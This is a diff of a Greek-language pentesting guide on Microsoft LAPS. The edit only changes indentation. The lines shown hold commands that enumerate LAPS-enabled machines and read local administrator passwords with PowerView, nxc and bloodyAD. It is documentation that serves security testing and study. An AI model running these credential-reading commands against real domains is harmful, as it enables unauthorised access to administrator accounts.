@@ -51,12 +51,12 @@ Get-DomainGPO | ? { $_.DisplayName -like "*laps*" } | select DisplayName, Name, 
 
 # Legacy Microsoft LAPS-enabled computers (any Domain User can usually read the expiration attribute)
 Get-DomainObject -SearchBase "LDAP://DC=sub,DC=domain,DC=local" |
-? { $_."ms-mcs-admpwdexpirationtime" -ne $null } |
-select DnsHostname
+  ? { $_."ms-mcs-admpwdexpirationtime" -ne $null } |
+  select DnsHostname
 
 # Native Windows LAPS-enabled computers
 Get-DomainObject -LDAPFilter '(|(msLAPS-PasswordExpirationTime=*)(msLAPS-EncryptedPassword=*)(msLAPS-Password=*))' |
-select DnsHostname
+  select DnsHostname
 ```
 ## Πρόσβαση σε κωδικούς LAPS
 
@@ -157,8 +157,8 @@ nxc smb 10.10.10.0/24 -u user-can-read-laps -p 'Passw0rd!' --laps customadmin
 
 # Legacy Microsoft LAPS with bloodyAD
 bloodyAD --host 10.10.10.10 -d contoso.local -u user -p 'Passw0rd!' \
-get search --filter '(ms-mcs-admpwdexpirationtime=*)' \
---attr ms-mcs-admpwd,ms-mcs-admpwdexpirationtime
+  get search --filter '(ms-mcs-admpwdexpirationtime=*)' \
+  --attr ms-mcs-admpwd,ms-mcs-admpwdexpirationtime
 ```
 Σημειώσεις:
 
